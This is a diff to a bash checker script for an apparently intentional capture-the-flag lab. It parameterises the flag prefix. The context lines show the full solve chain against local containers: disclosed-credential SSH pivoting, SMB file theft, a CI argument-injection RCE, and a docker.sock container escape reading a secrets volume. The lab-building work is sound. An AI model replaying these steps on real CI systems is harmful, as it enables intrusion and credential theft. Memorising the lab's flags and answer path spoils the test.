@@ -8,6 +8,7 @@
 # CI/CD argument-injection RCE on ci-runner and the real docker.sock
 # container escape -- never via any build-only shortcut.
 set -euo pipefail
+FLAG_PREFIX="${FLAG_PREFIX:-HLC}"
 cd "$(dirname "$0")/.."
 
 WEB_PORT=8080
@@ -23,7 +24,7 @@ check() {
     want=$(python3 -c "
 import hmac, hashlib
 d = hmac.new('$RELEASE_SECRET'.encode(), f'domainzero-god-pipeline:$n'.encode(), hashlib.sha256).hexdigest()
-print(f'HLC{{{d[:10]}}}')")
+print(f'$FLAG_PREFIX{{{d[:10]}}}')")
     if [ "$got" = "$want" ]; then
         echo "flag $n: OK ($got)"
     else
@@ -41,19 +42,19 @@ SSH() { sshpass -p "$PIPELINE_OPS_PASSWORD" ssh -o StrictHostKeyChecking=no -o U
 command -v sshpass >/dev/null 2>&1 || { echo "sshpass is required on the build host to run this script" >&2; exit 1; }
 
 echo "== Flag 1: dashboard homepage =="
-F1=$(curl -s "http://localhost:$WEB_PORT/" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F1=$(curl -s "http://localhost:$WEB_PORT/" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 1 "$F1"
 
 echo "== Flag 2: docs page (also discloses pipeline-ops's debug-shell creds) =="
 DOCS=$(curl -s "http://localhost:$WEB_PORT/docs")
-F2=$(echo "$DOCS" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F2=$(echo "$DOCS" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 2 "$F2"
 echo "$DOCS" | grep -q "pipeline-ops" || { echo "docs page doesn't disclose the pipeline-ops foothold" >&2; exit 1; }
 
 echo "== Flag 3: pivot via pipeline-ops SSH -- ad-dc has no published port of its =="
 echo "== own, so this debug shell is the only network path onto it at all =="
 WELCOME=$(SSH "smbclient //ad-dc/it-onboarding -N -c 'get welcome.txt /tmp/welcome.txt' >/dev/null 2>&1; cat /tmp/welcome.txt")
-F3=$(echo "$WELCOME" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F3=$(echo "$WELCOME" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 3 "$F3"
 
 CREDS=$(SSH "smbclient //ad-dc/it-onboarding -N -c 'get ci-dashboard-access.txt /tmp/creds.txt' >/dev/null 2>&1; cat /tmp/creds.txt")
@@ -76,7 +77,7 @@ for line in unfolded:
         print(line.split(':', 1)[1].strip())
         break
 ")
-F4=$(echo "$DESC" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F4=$(echo "$DESC" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 4 "$F4"
 echo "$DESC" | grep -qi "target" || { echo "ci-viewer's description doesn't hint at the nightly-build 'target' param" >&2; exit 1; }
 
@@ -87,7 +88,7 @@ curl -s -c "$JAR" -X POST "http://localhost:$WEB_PORT/api/login" -H 'Content-Typ
 grep -qE '"ok":[[:space:]]*true' "$WORK/login.json" || { echo "login as ci-viewer failed: $(cat "$WORK/login.json")" >&2; exit 1; }
 
 JOB_PAGE=$(curl -s -b "$JAR" "http://localhost:$WEB_PORT/jobs/nightly-build")
-F5=$(echo "$JOB_PAGE" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F5=$(echo "$JOB_PAGE" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 5 "$F5"
 
 echo "== Confirming the job is actually gated (no session = denied) =="
@@ -108,20 +109,20 @@ run_injected() {
 
 echo "== Flag 6: THE real CI/CD argument-injection RCE -- reading ci-runner's own =="
 echo "== local proof file through the unsanitized 'target' parameter =="
-F6=$(run_injected "cat /opt/app/data/flag6.txt" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F6=$(run_injected "cat /opt/app/data/flag6.txt" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 6 "$F6"
 
 echo "== Flags 7-10: the real container escape -- ci-runner's own mounted =="
 echo "== /var/run/docker.sock, used (via the same RCE) to spin up a fresh =="
 echo "== throwaway container reaching a named volume nothing else has mounted =="
 HOSTSEC_OUT=$(run_injected "DOCKER_API_VERSION=1.44 docker run --rm -v meridian-pipeline-host-secrets:/data alpine cat /data/escape-confirmed.txt /data/next-steps.txt /data/decommission-notes.txt /data/root.txt")
-F7=$(echo "$HOSTSEC_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n 1p)
+F7=$(echo "$HOSTSEC_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n 1p)
 check 7 "$F7"
-F8=$(echo "$HOSTSEC_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n 2p)
+F8=$(echo "$HOSTSEC_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n 2p)
 check 8 "$F8"
-F9=$(echo "$HOSTSEC_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n 3p)
+F9=$(echo "$HOSTSEC_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n 3p)
 check 9 "$F9"
-F10=$(echo "$HOSTSEC_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | sed -n 4p)
+F10=$(echo "$HOSTSEC_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | sed -n 4p)
 check 10 "$F10"
 
 echo
